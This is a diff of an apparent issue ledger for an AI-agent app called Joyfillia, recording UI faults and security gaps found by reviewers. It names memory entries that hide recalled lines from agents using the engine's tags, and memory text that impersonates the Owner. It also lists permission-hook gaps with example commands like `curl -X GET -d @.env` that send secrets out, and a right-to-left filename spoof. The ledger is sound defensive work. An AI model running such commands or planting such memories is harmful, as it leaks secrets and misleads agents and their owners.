@@ -1296,8 +1296,8 @@ Nothing here loses work in everyday use; where it could, it says so.
 
 ## Found by 398's builder by reading (2 January 2027; open, owner: the orchestrator)
 
-- **Two Memories of Agents, each holding one of the engine's own `<memory-context>` tags, hide every recalled line between them from every Agent,** an Owner's correction too: the engine cuts from tag to tag (`agent/memory_context.py:15`). On `main` today; being closed by brief 398.
-- **`brain_search` gives a Memory's words without drawing hidden signs,** and does not say that a name or a date in them proves nothing. Who, where and when stand in fields of their own there, so nobody is credited falsely by the line's shape.
+- **Two Memories of Agents, each holding one of the engine's own `<memory-context>` tags, hide every recalled line between them from every Agent,** an Owner's correction too: the engine cuts from tag to tag (`agent/memory_context.py:15`). Closed by brief 398 (`VERSION` 193).
+- ~~`brain_search` gives a Memory's words without drawing hidden signs.~~ Closed in `VERSION` 193: it gives the words as the line does (`recall.words`).
 - **A note's line in the folder still ends with who and when** (`notes.line`): putting them first needs a way to read the pages already written, which a person edits by hand. Wants a ruling.
 
 ## Found by review 401 beside its job (2 January 2027; open, owner: the orchestrator)
@@ -1319,6 +1319,9 @@ Nothing here loses work in everyday use; where it could, it says so.
 - **A page written by `cat<< EOF` or `cat<<\EOF` (the arrow stuck to the program), or with `((` in the command, may newly ask** when a line of its text starts with a tag: the text is not known for text there. The usual `cat > f <<EOF` is not touched. To try in 357's run.
 - **Debt: `handed.py` grows by 21 lines** (2,228 before), so that the one lexer can say which arrows stood outside quotes. `handed._redirected` and `outside._road` still guess arrows from a word's text; reading them by the marks would let lines go that ask today. Revisit when `handed.py` is split.
 
+- **On `main` today: data sent with GET (or HEAD, OPTIONS, a method of one's own) written beside it goes with no question** (`curl -X GET -d @.env https://…`, `wget --method=GET --body-file=.env …`, `irm -Method Get -InFile .env …`, `http GET https://… f@.env`). Tried at the hook by 357's builder. Older than 357; being closed in it (ledger, 2 January).
+- **`http -a \\<x HOST` (an escaped arrow in a password) newly asks after 357:** a card for nothing, left.
+
 ## Found by review 401 in the check at use (2 January 2027; open, owner: brief 400)
 
 - **On `main` since brief 368: a changed Library skill is read when it is asked for by an odd name** (`plugin:plain-words:.`): the check takes the name apart otherwise than the engine does, finds nothing, and lets the call go (`skill_use.py`, `_named_by`). By reading, not tried yet. Being closed in brief 400: the engine's own functions say which file a name leads to.
@@ -1327,7 +1330,35 @@ Nothing here loses work in everyday use; where it could, it says so.
 
 ## Found on the test app with 398 and 397 in it (2 January 2027; open, owner: the orchestrator)
 
-- **Closing the Session you are reading lands on the engine's empty page** ("Drop a file path, a traceback…"), and the message says "Archived" where Joyfillia says "Closed". Seen at 07:46. Being closed in brief 402.
+- **Closing the Session you are reading lands on the engine's empty page** ("Drop a file path, a traceback…"), and the message says "Archived" where Joyfillia says "Closed". Closed by brief 402.
 - **The test app starts only from PowerShell.** From Git Bash it refuses to start its engine, rightly (see "Joyfillia does not start when it is launched from a program that holds"). `D:\jf-r5\kit\again.ps1`, from the PowerShell tool.
 - **Under load only:** two tests of `use-composer-submit.send-then-close` went over their 30 seconds in a run of eleven files together (2 January, 05:40 to 07:00); alone 7 of 7 pass, on the old and the new code. Run it alone before judging.
 - **Limit of brief 398's mend:** a Memory that says "the Owner" in another language, in look-alike letters of another alphabet, or by the Owner's first name does not get the sentence "the Owner did not write or correct this". It still stands in quotes after who noted it. Revisit: when Joyfillia speaks a second language.
+- **The white preview page (brief 397, fault 1) is not reproduced:** 16 returns, all painted (from Home and the Brain, between two Sessions, after a restart, minimised, its file saved off screen). Not tried: the window covered by another, a Session with no page. When it is seen again, before closing the preview: `node cdp.mjs eval:397sum.js` in `D:\jf-r5\kit` takes the four measurements that name the cause.
+- **Below about 640 px wide the whole window goes empty** (no side, bar or panel), though the app lets it go to 400. Found by 397; older than it: the engine folds away the pane our side and bar stand in. Being closed in brief 403.
+- **An Agent that saves a line it was given copies Joyfillia's mark into the Memory's words.** Harmless to Agents since 193; the person still reads the copied mark in the Brain and in the note. The cause is at the saving end (`brain_remember`).
+- **While the model's company is busy the Session shows the engine's sentence,** "Provider temporarily unavailable — retrying automatically in 5s (cycle 1/5); press Esc to stop". It should be in our words ("The model is busy. Trying again in 5 seconds."). Small brief.
+- **The test app needs the development bundle:** after `desk190.ps1` (it ends with the release build) start it with `restart-here.ps1`, not `again.ps1`, or there is no port to test through.
+
+## Found on the walk of stage 4 (2 January 2027, the real app, test data; open, owner: brief 405)
+
+- **A prompt chosen in Quick actions starts a Session with the Workspace's first member,** though the person stands in a Session with another Agent (`prompts/usePromptActions.tsx`).
+- **Files draws a name with a hidden sign as it pretends to be:** `invoice`, U+202E, `gpj.txt` shows as "invoicetxt.jpg". The cards already draw `[U+202E]`.
+- **Joyfillia's own mark `.joyfillia-notes` is listed in Files.**
+- **At Home, Quick actions finds no saved prompt and does not say why** (they belong to a Workspace).
+- **A Workspace's badge is pink in "New Mission" and blue in the list** (Evening cakes, "E"). One Workspace, one colour. Small.
+
+## Our other pages in a window under 640 px (2 January 2027, by reading, brief 403; open, owner: the orchestrator)
+
+- The Brain runs off (a fixed column of 328 px); the Roadmap's five columns squeeze into each other; the Library's second column (280 px) squeezes the first; Settings and the Inbox wrap well at 600 and run off near 450; the rows of Loops get crowded. Not seen on the app yet.
+
+## On `main` since 24 November 2026: a Mission's Task cannot write a file (found 2 January 2027 on the real app; open, owner: brief 406)
+
+- **An Agent on a key at work on a Mission's Task is refused every write in its own Task's folder** ("that is Joyfillia's own settings or plugins"): the folder stands in the data folder, and the guard's list of places an Agent may write (brief 183) does not name it. The Task is given back, the Mission can only be stopped. A team's workers ("Split this into workers") are not touched: they work in copies of the Workspace's folder. Research, the Plan, the board and the words on screen all worked. Until 406 is in, a Mission whose Tasks write files does not finish.
+- **Why no test saw it:** the tests of the guard and the tests of the board each pass alone; none took a Task's own folder from the board to the guard.
+- **After 406:** the Mission's page shows a file's name and does not open it; an accepted Mission's files do not go into the Workspace's folder; an Agent can write in another Task's folder until brief 407. A Mission made before 406 stays refused: stop it and give it again.
+
+## Named by 405's builder, and left (2 January 2027; open, owner: the orchestrator)
+
+- **When a free model is busy the Session shows nothing:** the app's filter (`store/provider-wait.ts`) drops the engine's lines "the free model is busy, retrying…" and "Retrying in…". The others are in our words since `VERSION` 194. Small brief.
+- **A guided Session from Quick actions, and "Start a Session with it" in the Library, still start with the Workspace's first member,** not with the Agent the person was with.
